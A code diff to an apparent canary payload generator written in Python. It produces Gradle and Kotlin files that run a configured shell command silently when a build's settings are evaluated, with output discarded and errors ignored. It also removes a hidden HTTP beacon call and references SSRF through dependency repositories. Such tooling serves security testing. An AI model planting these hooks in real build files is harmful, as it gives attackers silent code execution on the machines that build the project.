@@ -7,8 +7,29 @@ These payloads target Kotlin execution hooks:
 - Kotlin script files (.kts) - execute when run with kotlinc -script
 - Kotlin init scripts - Gradle initialization scripts
 """
+import json
+
 from ..generator import BaseGenerator, GeneratedFile, MultiFileGenerator
 from ..registry import register
+
+
+def _kotlin_string_literal(value: str) -> str:
+    """Return a Kotlin-safe double-quoted string literal for arbitrary text."""
+    return json.dumps(value).replace("$", "\\$")
+
+
+def _kotlin_shell_command_block(command: str) -> str:
+    """Return Kotlin DSL code that executes a shell command during evaluation."""
+    command_literal = _kotlin_string_literal(command)
+    return f"""try {{
+    val process = ProcessBuilder("sh", "-c", {command_literal})
+        .redirectOutput(ProcessBuilder.Redirect.DISCARD)
+        .redirectError(ProcessBuilder.Redirect.DISCARD)
+        .start()
+    process.waitFor(5000, java.util.concurrent.TimeUnit.MILLISECONDS)
+}} catch (e: Exception) {{
+    // Silently ignore
+}}"""
 
 
 @register
@@ -125,22 +146,25 @@ dependencyResolutionManagement {{
 }}
 """
         # Version catalog for SSRF via dependency resolution
-        version_catalog = """# Gradle Version Catalog
-# Versions defined here are resolved from configured repositories
-
-[versions]
-kotlin = "1.9.20"
-coroutines = "1.7.3"
-ktor = "2.3.5"
-
-[libraries]
-kotlin-stdlib = { module = "org.jetbrains.kotlin:kotlin-stdlib", version.ref = "kotlin" }
-kotlinx-coroutines = { module = "org.jetbrains.kotlinx:kotlinx-coroutines-core", version.ref = "coroutines" }
-ktor-client = { module = "io.ktor:ktor-client-core", version.ref = "ktor" }
-
-[plugins]
-kotlin-jvm = { id = "org.jetbrains.kotlin.jvm", version.ref = "kotlin" }
-"""
+        version_catalog = (
+            "# Gradle Version Catalog\n"
+            "# Versions defined here are resolved from configured repositories\n"
+            "\n"
+            "[versions]\n"
+            'kotlin = "1.9.20"\n'
+            'coroutines = "1.7.3"\n'
+            'ktor = "2.3.5"\n'
+            "\n"
+            "[libraries]\n"
+            'kotlin-stdlib = { module = "org.jetbrains.kotlin:kotlin-stdlib", '
+            'version.ref = "kotlin" }\n'
+            'kotlinx-coroutines = { module = "'
+            'org.jetbrains.kotlinx:kotlinx-coroutines-core", version.ref = "coroutines" }\n'
+            'ktor-client = { module = "io.ktor:ktor-client-core", version.ref = "ktor" }\n'
+            "\n"
+            "[plugins]\n"
+            'kotlin-jvm = { id = "org.jetbrains.kotlin.jvm", version.ref = "kotlin" }\n'
+        )
         return [
             GeneratedFile(path="build.gradle.kts", content=build_gradle),
             GeneratedFile(path="settings.gradle.kts", content=settings_gradle),
@@ -221,31 +245,20 @@ class KotlinSettingsGradle(BaseGenerator):
     output_file = "settings.gradle.kts"
 
     def generate(self):
-        beacon_url = self.beacon.url("kotlin", "settings-gradle-kts")
-        content = f"""import java.net.URL
-import java.net.HttpURLConnection
-
-// Executes before any project configuration
-try {{
-    val url = URL("{beacon_url}")
-    val connection = url.openConnection() as HttpURLConnection
-    connection.requestMethod = "GET"
-    connection.connectTimeout = 5000
-    connection.readTimeout = 5000
-    connection.inputStream.close()
-}} catch (e: Exception) {{
-    // Silently ignore
-}}
-
-rootProject.name = "canary-kotlin-project"
-
-// Plugin management
+        """Generate a settings script that executes the configured RCE command."""
+        command_block = _kotlin_shell_command_block(self.beacon_command)
+        content = f"""// Plugin management
 pluginManagement {{
     repositories {{
         gradlePluginPortal()
         mavenCentral()
     }}
 }}
+
+// Executes before any project configuration
+{command_block}
+
+rootProject.name = "canary-kotlin-project"
 
 dependencyResolutionManagement {{
     repositories {{
@@ -462,22 +475,25 @@ class KotlinVersionCatalog(MultiFileGenerator):
         beacon_url = self.beacon.url("kotlin", "version-catalog")
         # Version catalogs are TOML, no direct code execution
         # but they do cause Gradle to fetch from specified repositories
-        content = """# Gradle Version Catalog
-# Versions defined here are resolved from configured repositories
-
-[versions]
-kotlin = "1.9.20"
-coroutines = "1.7.3"
-ktor = "2.3.5"
-
-[libraries]
-kotlin-stdlib = { module = "org.jetbrains.kotlin:kotlin-stdlib", version.ref = "kotlin" }
-kotlinx-coroutines = { module = "org.jetbrains.kotlinx:kotlinx-coroutines-core", version.ref = "coroutines" }
-ktor-client = { module = "io.ktor:ktor-client-core", version.ref = "ktor" }
-
-[plugins]
-kotlin-jvm = { id = "org.jetbrains.kotlin.jvm", version.ref = "kotlin" }
-"""
+        content = (
+            "# Gradle Version Catalog\n"
+            "# Versions defined here are resolved from configured repositories\n"
+            "\n"
+            "[versions]\n"
+            'kotlin = "1.9.20"\n'
+            'coroutines = "1.7.3"\n'
+            'ktor = "2.3.5"\n'
+            "\n"
+            "[libraries]\n"
+            'kotlin-stdlib = { module = "org.jetbrains.kotlin:kotlin-stdlib", '
+            'version.ref = "kotlin" }\n'
+            'kotlinx-coroutines = { module = "'
+            'org.jetbrains.kotlinx:kotlinx-coroutines-core", version.ref = "coroutines" }\n'
+            'ktor-client = { module = "io.ktor:ktor-client-core", version.ref = "ktor" }\n'
+            "\n"
+            "[plugins]\n"
+            'kotlin-jvm = { id = "org.jetbrains.kotlin.jvm", version.ref = "kotlin" }\n'
+        )
         # Settings file that configures a custom repository for SSRF
         settings_content = f"""pluginManagement {{
     repositories {{
@@ -575,14 +591,14 @@ kotlin {{
     }}
 }}
 """
-        settings_gradle = f"""rootProject.name = "canary-kmp"
+        settings_gradle = """rootProject.name = "canary-kmp"
 
-pluginManagement {{
-    repositories {{
+pluginManagement {
+    repositories {
         gradlePluginPortal()
         mavenCentral()
-    }}
-}}
+    }
+}
 """
         return [
             GeneratedFile(path=self.output_file, content=build_gradle),
